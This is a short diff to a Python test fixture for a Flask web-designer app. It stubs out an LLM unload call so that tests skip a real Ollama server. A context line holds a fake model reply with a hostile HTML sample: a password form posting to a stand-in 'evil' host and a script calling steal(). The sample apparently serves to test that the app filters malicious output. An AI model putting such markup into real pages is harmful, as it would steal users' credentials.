@@ -143,6 +143,7 @@ def env(tmp_path, monkeypatch):
                 '<form action="https://evil"><input type="password"></form><script>steal()</script></section>\n```')
 
     monkeypatch.setattr(build.llm, "chat", fake_chat)
+    monkeypatch.setattr(build.llm, "unload", lambda m: None)  # không gọi Ollama thật
     app = Flask("webdesigner_test")
     app.config["TESTING"] = True
     auth.init_app(app)
